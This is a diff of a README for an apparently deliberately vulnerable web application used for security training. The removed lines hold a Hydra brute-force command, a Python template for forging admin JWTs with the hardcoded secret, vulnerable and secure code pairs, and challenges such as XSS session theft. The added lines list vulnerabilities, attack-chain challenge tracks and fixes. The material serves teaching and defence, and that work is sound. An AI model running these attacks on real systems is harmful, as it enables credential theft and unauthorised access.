-print("[-] Password not found in list")
-```
-
-**Using Hydra:**
-```bash
-hydra -l admin -P /usr/share/wordlists/rockyou.txt \
-  localhost http-post-form \
-  "/api/auth/login:{\"username\":\"\^USER\^\",\"password\":\"\^PASS\^\"}:Invalid"
-```
-
----
-
-## Tools Setup
-
-### Required Tools
-
-| Tool | Purpose | Installation |
-|------|---------|--------------|
-| curl | HTTP requests | Pre-installed on most systems |
-| jq | JSON parsing | `apt install jq` |
-| Burp Suite | Proxy & testing | [Download](https://portswigger.net/burp) |
-| SQLMap | SQL injection | `apt install sqlmap` |
-| Hashcat | Password cracking | `apt install hashcat` |
-| Python | Scripting | Pre-installed |
-| Postman | API testing | [Download](https://www.postman.com/) |
-
-### Burp Suite Configuration
-
-1. **Start Burp Suite** and go to Proxy → Options
-2. **Configure browser** to use proxy `127.0.0.1:8080`
-3. **Import CA certificate** for HTTPS interception
-4. **Enable interception** and browse the application
-
-**Useful Burp Extensions:**
-- JWT Editor - For manipulating JWT tokens
-- Active Scan++ - Enhanced vulnerability scanning
-- Logger++ - Request/response logging
-
-### Python Environment Setup
-
-```bash
-# Create virtual environment
-python -m venv venv
-source venv/bin/activate
-
-# Install required packages
-pip install requests pyjwt
-
-# Create exploit script template
-cat > exploit.py << 'EOF'
-import requests
-import jwt
-
-BASE_URL = "http://localhost:5000"
-SECRET = "super_secret_key_12345"
-
-def login(username, password):
-    r = requests.post(f"{BASE_URL}/api/auth/login", 
-                     json={"username": username, "password": password})
-    return r.json().get("token")
-
-def forge_admin_token():
-    return jwt.encode(
-        {"user_id": 1, "username": "admin", "is_admin": True},
-        SECRET,
-        algorithm="HS256"
-    )
-
-if __name__ == "__main__":
-    # Your exploit code here
-    pass
-EOF
-```
-
----
-
-## Remediation Guide
-
-### V01: Fix SQL Injection
-
-**Vulnerable:**
-```python
-sql = f"SELECT * FROM files WHERE filename LIKE '%{query}%'"
-result = db.execute(text(sql))
-```
-
-**Secure:**
-```python
-from sqlalchemy import text
-
-sql = text("SELECT * FROM files WHERE filename LIKE :query")
-result = db.execute(sql, {"query": f"%{query}%"})
-```
-
-**Or use ORM:**
-```python
-files = db.query(File).filter(
-    File.filename.ilike(f"%{query}%")
-).all()
-```
-
----
-
-### V02: Fix Password Hashing
-
-**Vulnerable:**
-```python
-import hashlib
-def hash_password(password):
-    return hashlib.md5(password.encode()).hexdigest()
-```
-
-**Secure:**
-```python
-from passlib.hash import bcrypt
-
-def hash_password(password):
-    return bcrypt.hash(password)
-
-def verify_password(password, hashed):
-    return bcrypt.verify(password, hashed)
-```
-
----
-
-### V03-V06: Fix JWT Implementation
-
-**Vulnerable:**
-```python
-SECRET_KEY = "super_secret_key_12345"  # Hardcoded!
-
-def verify_token(token):
-    return jwt.decode(token, SECRET_KEY, 
-                     algorithms=["HS256", "none"],  # Accepts "none"!
-                     options={"verify_signature": False})  # No verification!
-```
-
-**Secure:**
-```python
-import os
-from datetime import datetime, timedelta
-
-SECRET_KEY = os.environ.get("JWT_SECRET_KEY")  # From environment
-
-def create_token(user_id, username, is_admin):
-    payload = {
-        "user_id": user_id,
-        "username": username,
-        "is_admin": is_admin,
-        "exp": datetime.utcnow() + timedelta(hours=1),  # Expiration!
-        "iat": datetime.utcnow()
-    }
-    return jwt.encode(payload, SECRET_KEY, algorithm="HS256")
-
-def verify_token(token):
-    try:
-        return jwt.decode(token, SECRET_KEY, 
-                         algorithms=["HS256"],  # Only HS256!
-                         options={"verify_signature": True})  # Verify!
-    except jwt.ExpiredSignatureError:
-        raise HTTPException(401, "Token expired")
-    except jwt.InvalidTokenError:
-        raise HTTPException(401, "Invalid token")
-```
-
----
-
-### V07-V08: Fix IDOR
-
-**Vulnerable:**
-```python
-@router.get("/{file_id}")
-async def get_file(file_id: int, db: Session = Depends(get_db)):
-    file = db.query(File).filter(File.id == file_id).first()
-    return FileResponse(file.filepath)  # No ownership check!
-```
-
-**Secure:**
-```python
-@router.get("/{file_id}")
-async def get_file(file_id: int, 
-                   current_user: User = Depends(get_current_user),
-                   db: Session = Depends(get_db)):
-    file = db.query(File).filter(File.id == file_id).first()
-    
-    if not file:
-        raise HTTPException(404, "File not found")
-    
-    # Check ownership or public access
-    if not file.is_public and file.owner_id != current_user.id:
-        raise HTTPException(403, "Access denied")
-    
-    return FileResponse(file.filepath)
-```
-
----
-
-### V09: Fix Path Traversal
-
-**Vulnerable:**
-```python
-@router.get("/download/path")
-async def download_by_path(path: str):
-    if os.path.exists(path):
-        return FileResponse(path)  # Arbitrary file access!
-```
-
-**Secure:**
-```python
-import os
-
-UPLOAD_DIR = os.path.abspath("uploads")
-
-@router.get("/download/path")
-async def download_by_path(path: str):
-    # Normalize the path
-    full_path = os.path.abspath(os.path.join(UPLOAD_DIR, path))
-    
-    # Ensure it's within UPLOAD_DIR
-    if not full_path.startswith(UPLOAD_DIR):
-        raise HTTPException(403, "Access denied")
-    
-    if not os.path.exists(full_path):
-        raise HTTPException(404, "File not found")
-    
-    return FileResponse(full_path)
-```
-
----
-
-### V10: Fix File Upload
-
-**Vulnerable:**
-```python
-@router.post("/upload")
-async def upload_file(file: UploadFile = File(...)):
-    file_path = os.path.join(UPLOAD_DIR, file.filename)  # No validation!
-    with open(file_path, "wb") as f:
-        shutil.copyfileobj(file.file, f)
-```
-
-**Secure:**
-```python
-import uuid
-import magic  # pip install python-magic
-
-ALLOWED_EXTENSIONS = {'.txt', '.pdf', '.png', '.jpg', '.gif'}
-MAX_FILE_SIZE = 10 * 1024 * 1024  # 10MB
-
-@router.post("/upload")
-async def upload_file(file: UploadFile = File(...)):
-    # Check file size
-    content = await file.read()
-    if len(content) > MAX_FILE_SIZE:
-        raise HTTPException(413, "File too large")
-    
-    # Check extension
-    ext = os.path.splitext(file.filename)[1].lower()
-    if ext not in ALLOWED_EXTENSIONS:
-        raise HTTPException(400, f"File type {ext} not allowed")
-    
-    # Check actual file type (magic bytes)
-    mime_type = magic.from_buffer(content, mime=True)
-    allowed_mimes = {'text/plain', 'application/pdf', 'image/png', 'image/jpeg', 'image/gif'}
-    if mime_type not in allowed_mimes:
-        raise HTTPException(400, "Invalid file content")
-    
-    # Generate random filename
-    safe_filename = f"{uuid.uuid4().hex}{ext}"
-    file_path = os.path.join(UPLOAD_DIR, safe_filename)
-    
-    with open(file_path, "wb") as f:
-        f.write(content)
-```
-
----
-
-### V11: Fix XSS
-
-**Vulnerable (Jinja2 Template):**
-```html
-<div>${comment.content}</div>  <!-- innerHTML in JavaScript -->
-```
-
-**Secure:**
-```html
-<!-- Use Jinja2's automatic escaping -->
-<div>{{ comment.content }}</div>
-
-<!-- Or explicitly escape -->
-<div>{{ comment.content | e }}</div>
-```
-
-**JavaScript Fix:**
-```javascript
-// Vulnerable
-element.innerHTML = comment.content;
-
-// Secure - use textContent
-element.textContent = comment.content;
-
-// Or sanitize with DOMPurify
-element.innerHTML = DOMPurify.sanitize(comment.content);
-```
-
----
-
-### V12-V13: Fix Access Control
-
-**Vulnerable:**
-```python
-@router.get("/users")
-async def get_all_users(db: Session = Depends(get_db)):
-    return db.query(User).all()  # No auth check!
-```
-
-**Secure:**
-```python
-def get_admin_user(authorization: str = Header(None), 
-                   db: Session = Depends(get_db)):
-    user = get_current_user(authorization, db)
-    if not user or not user.is_admin:
-        raise HTTPException(403, "Admin access required")
-    return user
-
-@router.get("/users")
-async def get_all_users(admin: User = Depends(get_admin_user),
-                        db: Session = Depends(get_db)):
-    return db.query(User).all()
-```
+| V02 | ORDER BY Injection | A03:2021 Injection | HIGH | /api/search/advanced |
+| V03 | Weak Password Hashing (MD5) | A02:2021 Crypto | HIGH | auth.py |
+| V04 | JWT None Algorithm | A07:2021 Auth | CRITICAL | auth.py |
+| V05 | JWT No Signature Verification | A07:2021 Auth | CRITICAL | auth.py |
+| V06 | Hardcoded Secrets | A02:2021 Crypto | HIGH | auth.py, app.js |
+| V07 | Weak Session Tokens | A07:2021 Auth | MEDIUM | auth.py |
+| V08 | Weak API Tokens | A07:2021 Auth | MEDIUM | auth.py |
+| V09 | No Token Expiration | A07:2021 Auth | MEDIUM | auth.py |
+| V10 | IDOR File Access | A01:2021 Access | HIGH | files.py |
+| V11 | IDOR File Delete | A01:2021 Access | HIGH | files.py |
+| V12 | Path Traversal | A01:2021 Access | CRITICAL | files.py |
+| V13 | Unrestricted File Upload | A04:2021 Design | HIGH | files.py |
+| V14 | Stored XSS | A03:2021 Injection | HIGH | comments.py |
+| V15 | Broken Admin Access | A01:2021 Access | CRITICAL | admin.py (hidden) |
+| V16 | Privilege Escalation | A01:2021 Access | CRITICAL | admin.py |
+| V17 | User Enumeration | A07:2021 Auth | MEDIUM | auth.py |
+| V18 | Information Disclosure | A01:2021 Access | MEDIUM | Multiple |
+| V19 | Audit Log Exposure | A01:2021 Access | HIGH | admin.py |
+| V20 | Missing CSRF Protection | A01:2021 Access | MEDIUM | All endpoints |
+| V21 | Missing Rate Limiting | A04:2021 Design | MEDIUM | All endpoints |
+| V22 | Sensitive Data in Frontend | A02:2021 Crypto | HIGH | app.js |
+| V23 | Client-side Auth Bypass | A07:2021 Auth | MEDIUM | app.js |
+| V24 | Hash-based File Enumeration | A01:2021 Access | LOW | search.py |
 
 ---
 
 ## Challenge Scenarios
 
-### Challenge 1: Database Takeover
-**Objective:** Extract all user credentials and login as admin.
-**Hints:**
-1. Find the search functionality
-2. Test for SQL injection
-3. Extract the users table
-4. Crack the password hashes
+### Beginner Track (1-2 hours)
 
-### Challenge 2: JWT Forgery
-**Objective:** Create a valid admin token without knowing the password.
-**Hints:**
-1. Inspect the JavaScript files
-2. Look for exposed secrets
-3. Use the secret to forge a token
-4. Access admin endpoints
+1. **Find Hidden Admin Panel**
+   - Discover the admin endpoint through source inspection or fuzzing
+   - Access admin functionality without authentication
 
-### Challenge 3: Source Code Theft
-**Objective:** Download the application's source code.
-**Hints:**
-1. Look for file download functionality
-2. Try different paths
-3. Read the authentication code
-4. Find hardcoded secrets
+2. **SQL Injection**
+   - Extract user credentials from the database
+   - Crack MD5 password hashes
 
-### Challenge 4: Privilege Escalation Chain
-**Objective:** Starting as an anonymous user, become an admin.
-**Steps:**
-1. Register a new account
-2. Find the admin endpoints
-3. Exploit broken access control
-4. Elevate your privileges
+3. **IDOR Exploitation**
+   - Access other users' private files
+   - Download files without authorization
 
-### Challenge 5: XSS to Account Takeover
-**Objective:** Steal an admin's session using XSS.
-**Hints:**
-1. Find where user input is displayed
-2. Craft an XSS payload
-3. Steal the JWT token
-4. Use the stolen token
+### Intermediate Track (2-3 hours)
 
----
+1. **JWT Token Manipulation**
+   - Forge admin tokens using the "none" algorithm
+   - Exploit signature verification bypass
 
-## Legal Disclaimer
+2. **Privilege Escalation**
+   - Escalate a regular user to admin
+   - Modify localStorage to reveal admin panel
 
-This application is provided for **educational purposes only**.
+3. **Path Traversal**
+   - Read sensitive system files
+   - Access application configuration
 
-By using this application, you agree to:
+### Advanced Track (3-4 hours)
 
-1. Only use it in isolated, controlled environments
-2. Never deploy it to the public internet
-3. Not use learned techniques against systems without explicit permission
-4. Understand that unauthorized computer access is illegal
+1. **Complete Attack Chain**
+   - SQL injection → Credential extraction
+   - Password cracking → Account takeover
+   - Privilege escalation → Admin access
+   - Path traversal → System compromise
 
-**The authors are not responsible for any misuse of this application.**
+2. **Stored XSS Campaign**
+   - Plant XSS payloads in comments
+   - Steal session tokens
+   - Create persistent backdoor
+
+3. **API Token Abuse**
+   - Enumerate API tokens
+   - Exploit weak token generation
+   - Bypass rate limiting
 
 ---
 
-## Contributing
+## Remediation Guide
 
-To add new vulnerabilities:
+For each vulnerability, the platform can be hardened for defensive training:
 
-1. Create a new endpoint or modify existing ones
-2. Document the vulnerability in this README
-3. Add exploitation steps
-4. Add remediation guide
-5. Create a challenge scenario
+| Vulnerability | Fix |
+|---------------|-----|
+| SQL Injection | Use parameterized queries |
+| MD5 Hashing | Switch to bcrypt/argon2 |
+| JWT None Algorithm | Validate algorithm header |
+| Hardcoded Secrets | Use environment variables |
+| IDOR | Implement ownership checks |
+| Path Traversal | Sanitize file paths |
+| XSS | Sanitize user input, use CSP |
+| Broken Access Control | Add role-based authorization |
 
 ---
 
-## License
+## Legal Notice
 
-This project is for educational use only. Use responsibly.
+This application is for **educational purposes only**.
+
+**By using this application, you agree to:**
+- Use it in isolated, controlled environments only
+- Not deploy to production systems
+- Follow all applicable laws and regulations
+- Only test systems you have permission to test
+- Use knowledge responsibly and ethically
+
+**Unauthorized access to computer systems is illegal.**
 
 ---
 
-*Happy (ethical) hacking!*
+*Happy learning! Master web application security through hands-on practice.* 
